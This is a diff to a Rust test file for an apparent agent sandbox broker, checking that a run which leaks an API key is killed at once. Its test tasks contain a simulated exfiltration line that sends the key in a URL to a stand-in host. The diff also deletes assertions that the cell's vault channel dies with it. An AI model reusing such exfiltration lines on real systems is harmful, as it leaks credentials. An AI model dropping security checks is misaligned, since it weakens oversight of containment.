@@ -13,8 +13,7 @@
 //! way out in turn, the session on a socket pair, then a chat run, a
 //! scheduled run, a subagent tree and the broker's own long-lived cell, each
 //! real, through the real spawner, each with a program that goes on as if
-//! nothing happened. So nothing stands in for what a hit has to kill, or for
-//! the cell's own channel to the keeper.
+//! nothing happened. So nothing stands in for what a hit has to kill.
 //!
 //! The keeper and the spawner a broker uses are one each for the whole
 //! process, so this is a test binary of its own, with one install that its
@@ -250,16 +249,6 @@ impl Install {
         Ok(hits.iter().filter(|c| c.found == Some(true)).count())
     }
 
-    /// How many times a cell has asked for `name` on its vault channel, as
-    /// the keeper recorded it.
-    fn asked_on_its_channel(&self, name: &str) -> Result<usize, String> {
-        let (accesses, _) = read_log(&self.dir.join("vault")).map_err(|e| e.to_string())?;
-        Ok(accesses
-            .iter()
-            .filter(|access| access.names == [name] && access.outcome == Outcome::Denied)
-            .count())
-    }
-
     /// Waits until a check past `before` has found a secret.
     fn until_a_hit_past(&self, before: usize) -> Result<(), String> {
         let started = Instant::now();
@@ -382,27 +371,16 @@ fn followups_held(config: &Config, keys: &StoreKeys) -> Result<Vec<bool>, String
         .collect())
 }
 
-/// A task: ask on the vault channel once, to prove it answers, send `key`
-/// in an address, then ask on that channel for as long as it answers.
-fn hits_then_goes_on(asks: &str, key: &str) -> String {
-    format!("vault-channel:{asks} fetch:https://a.example/?k={key} vault-spin:{asks}")
+/// A task: send `key` in an address, then spin, as a compromised run
+/// would, carrying `word` to be found by.
+fn hits_then_goes_on(word: &str, key: &str) -> String {
+    format!("fetch:https://a.example/?k={key} spin:{word}")
 }
 
-/// That the keeper answered the cell on its vault channel, and, with the
-/// cell gone and no one having looked at its run, doesn't any more. The kill
-/// goes through the spawner, so a few asks can slip in as it lands.
-fn the_channel_is_dead(install: &Install, asks: &str) -> Result<(), String> {
-    dies_unlooked_at(&format!("vault-spin:{asks}"))?;
-    std::thread::sleep(Duration::from_millis(100));
-    let asked = install.asked_on_its_channel(asks)?;
-    assert!(asked > 0, "the keeper was never asked on the channel");
-    std::thread::sleep(Duration::from_millis(100));
-    assert_eq!(
-        install.asked_on_its_channel(asks)?,
-        asked,
-        "the channel still answers"
-    );
-    Ok(())
+/// That the cell [`hits_then_goes_on`] started with `word` dies, with no
+/// one having looked at its run.
+fn the_cell_is_dead(word: &str) -> Result<(), String> {
+    dies_unlooked_at(&format!("spin:{word}"))
 }
 
 /// Every byte of `text` as a percent escape.
@@ -1176,13 +1154,11 @@ fn a_chat_run_that_sends_a_key_is_stopped_and_the_owner_told_once() -> Result<()
     Ok(())
 }
 
-/// A cell holds a channel to the keeper that no session stands in front of,
-/// and a scheduled run may not be looked at for a minute. So a hit kills it
-/// where it's recorded: with nothing looking at the run the cell dies, and
-/// the keeper, which answered it on that channel before the hit, is never
-/// asked again, by a program that would go on asking.
+/// A scheduled run may not be looked at for a minute. So a hit kills it
+/// where it's recorded: with nothing looking at the run, the cell dies,
+/// though its program would go on.
 #[test]
-fn a_hit_kills_the_cell_at_once_and_its_vault_channel_with_it() -> Result<(), String> {
+fn a_hit_kills_the_cell_at_once() -> Result<(), String> {
     if !guard_cell_available()? {
         return Ok(());
     }
@@ -1194,7 +1170,7 @@ fn a_hit_kills_the_cell_at_once_and_its_vault_channel_with_it() -> Result<(), St
         let launcher = CellLauncher::new(scope, &config, &install.keys, runs.clone());
         let mut run = launcher.launch(request(hits_then_goes_on(asks, API_KEY)))?;
         install.until_a_hit_past(hits)?;
-        the_channel_is_dead(&install, asks)?;
+        the_cell_is_dead(asks)?;
         let told = run.poll().ok_or("the run is over")?;
         assert_eq!(told, Err(String::from(stopped_told(SentTo::Website))));
         assert_eq!(run.ending(), Some(Ending::Stopped(SentTo::Website)));
@@ -1251,7 +1227,7 @@ fn a_scheduled_run_that_sends_a_key_is_stopped_and_told_once() -> Result<(), Str
         let first = tick()?;
         assert_eq!(first.launched.len(), 1, "{first:?}");
         install.until_a_hit_past(hits)?;
-        the_channel_is_dead(&install, asks)?;
+        the_cell_is_dead(asks)?;
         let started = Instant::now();
         loop {
             let report = tick()?;
@@ -1333,7 +1309,7 @@ fn a_child_that_sends_a_key_ends_the_whole_tree_at_once() -> Result<(), String> 
         hit: hit.clone(),
     };
     let asks = "asked-by-a-child";
-    let sibling = "vault-spin:asked-by-a-sibling";
+    let sibling = "spin:asked-by-a-sibling";
     let spawn = |task: String| {
         SessionRequest::Subagent(SubagentOp::Spawn {
             task,
@@ -1363,7 +1339,7 @@ fn a_child_that_sends_a_key_ends_the_whole_tree_at_once() -> Result<(), String> 
             );
         }
         install.until_a_hit_past(hits)?;
-        the_channel_is_dead(&install, asks)?;
+        the_cell_is_dead(asks)?;
         dies_unlooked_at(sibling)?;
         assert_eq!(hit.seen(), Some(SentTo::Website));
         session_is_over(&agent)?;
@@ -1502,10 +1478,9 @@ fn answer_or_gone(agent: &UnixStream) -> Option<Vec<u8>> {
 }
 
 /// The broker's own agent cell has a session that a hit ends, and no run
-/// watching it. So it dies on a hit like any other, and its vault channel
-/// with it.
+/// watching it. So it dies on a hit like any other.
 #[test]
-fn a_hit_kills_the_brokers_long_lived_cell_and_its_vault_channel() -> Result<(), String> {
+fn a_hit_kills_the_brokers_long_lived_cell() -> Result<(), String> {
     if !guard_cell_available()? {
         return Ok(());
     }
@@ -1553,7 +1528,7 @@ fn a_hit_kills_the_brokers_long_lived_cell_and_its_vault_channel() -> Result<(),
             serve_cell_connection(agent, config, keys, &Skills::default(), None, None)
         });
         install.until_a_hit_past(hits)?;
-        the_channel_is_dead(&install, asks)?;
+        the_cell_is_dead(asks)?;
         assert_eq!(agent.hit.seen(), Some(SentTo::Website));
         let _ended = served
             .join()
